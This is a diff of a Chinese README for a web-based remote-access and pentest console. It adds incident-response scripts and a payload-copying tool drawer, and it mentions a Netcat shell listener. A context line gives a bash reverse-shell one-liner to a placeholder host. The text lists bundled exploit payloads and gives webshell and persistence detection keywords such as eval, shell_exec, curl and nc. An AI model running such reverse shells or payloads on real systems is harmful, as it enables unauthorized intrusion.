@@ -261,6 +261,28 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 - `NETCAT_PUBLIC_HOST`：生成 LDAP 的 `javaCodeBase` 用的对外主机，默认 `127.0.0.1`；容器/局域网打靶时在 `.env` 或环境里设成目标机能访问到的本机 IP，例如 `NETCAT_PUBLIC_HOST=192.168.0.123`。
 - Docker 部署已映射 `8888 / 6379 / 1389 / 8090 / 1099` 与 `9000-9010`，换端口时同步改 `docker-compose.yml`。
 
+### 应急排查脚本
+
+一个可在线编辑的脚本中心：把只读的排查命令一键推送到任意 SSH 连接执行，输出直接回显在页面里。脚本是纯文本，支持 `sh` / `bash` / `python3` / `perl`，参数框会作为位置参数 `$1` 传入（例如扫描根目录）。
+
+- **WebShell 定位**（`sh`）：四路交叉扫描指定的 Web 根目录 —— ① `mtime` 晚于 `ctime` 的文件（时间戳被回填的典型特征），② 高危关键词密度（`eval(`、`assert(`、`base64_decode`、`shell_exec`、`Runtime.getRuntime`、`ProcessBuilder` 等），③ 最近 7 天被改动的脚本文件，④ 小于 2KB 且含危险函数的「一句话」高发文件。最后给出可直接行动的汇总。
+- **监听端口与进程**（`sh`）：`ss -tulnp` → `netstat` → `lsof` 逐级降级，再把每个 pid 反查成可执行文件路径、运行用户与完整命令行；macOS/BSD 没有 `/proc`，自动改用 `lsof` + `ps`。
+- **持久化项检查**（`sh`）：`authorized_keys`（含权限与修改时间）、crontab、近 30 天新增的 systemd 单元、`rc.local` / `ld.so.preload` / `profile.d`，以及用户级自启动里命中 `curl|wget|base64|nc` 的可疑项。
+- **编辑**：左侧是脚本列表（内置脚本带 `builtin` 标记），保存即新建或更新当前脚本；内置脚本可以「恢复默认」但不能删除，「删除」只对自定义脚本生效。超时按脚本单独设置（默认 120 秒，上限 1800 秒），输出上限 4MB。
+- **落盘**：`data/scripts.json`。内置脚本带版本号，代码升级时会自动刷新；你自己写的脚本不会被覆盖。
+
+### 左侧 Hack-Tools 抽屉
+
+左侧边缘常驻一个抽屉，内置 [Hack-Tools](https://github.com/LasCC/Hack-Tools)（由 `hktdist` 打包，挂在 `/hktdist/`），方便在会话里随手抄 payload 与一行命令。
+
+- 点左侧 `🛠` 标签（触屏也可从屏幕左边缘右滑）展开，`✕` 或 `Esc` 收起，再点一次标签切换。
+- iframe 懒加载：第一次展开前不请求任何资源；展开/收起状态记在 `localStorage`。
+- 需要更大空间时点 `↗` 在新标签页打开。
+
+### 多语言（中 / 英）
+
+界面内置中文与英文，工具栏的 `EN` / `中` 按钮即时切换，选择记在 `localStorage`。静态文案走 `data-i18n` 键，动态渲染出来的文案按中文短语词典精确匹配替换，尚未翻译的会原样保留中文，不会出现裸露的 key。
+
 > 监听端口是**对外开放的服务**：只在需要的网络环境里启停，用完即停；不要在没有防护的情况下把 shell / LDAP / Redis 监听暴露到公网。所有接入会话都能被任何打开本页面的人接管，请自行加访问控制（反向代理鉴权、VPN、安全组）。
 
 ### VNC / RDP / Telnet
@@ -557,6 +579,7 @@ data/
 ├── screenshots/          # 卡片背景图：<连接ID>_<纳秒时间戳>.jpg|png（每连接只保留最新一张）
 ├── netcat.json           # Web Netcat 监听配置（端口、模式、规则、自动命令集）
 ├── netcat-payloads/      # 规则 / CodeBase 引用的 payload（启动时从仓库 payloads/ 自动灌入）
+├── scripts.json          # 应急排查脚本（内置 + 自定义，执行输出只回传浏览器）
 ```
 
 项目根 `payloads/` 是随镜像发布的载荷源（`exp.so`、`Exploit.class`、`spark-rce.jar`、`cc1/cc6/cc9/cb1` 等），见「内置 Exp Payload」。
@@ -653,6 +676,10 @@ data/
 | GET/DELETE | `/api/netcat/sessions`、`/api/netcat/sessions/:id` | 全部会话 / 断开指定会话 |
 | POST | `/api/netcat/sessions/:id/exec` | 在会话里执行命令（`{"cmd":"id"}`） |
 | GET/POST/DELETE | `/api/netcat/payloads`、`/api/netcat/payloads/:name` | 列出 / 上传（multipart `file`）/ 删除 payload 文件 |
+| GET/POST | `/api/scripts` | 应急排查脚本列表 / 新建 |
+| GET/PUT/DELETE | `/api/scripts/:id` | 读取 / 修改 / 删除脚本（内置脚本不可删除） |
+| POST | `/api/scripts/:id/reset` | 内置脚本恢复默认内容 |
+| POST | `/api/scripts/:id/run` | 在指定 SSH 连接上执行脚本（`{"connection_id":"…","arg":"/var/www"}`），返回输出、退出码与耗时 |
 | WS | `/ws/ssh/:id?cwd=…`、`/ws/vnc/:id`、`/ws/guacamole/:id`、`/ws/telnet/:id` | SSH / VNC / RDP / Telnet 会话通道；SSH 的 `cwd` 参数已废弃（保留兼容但忽略：不会再据此 exec/注入任何命令） |
 | WS | `/ws/netcat/:sessionId` | 把浏览器终端挂到某条 nc 会话（先回放历史，再双向透传） |
 
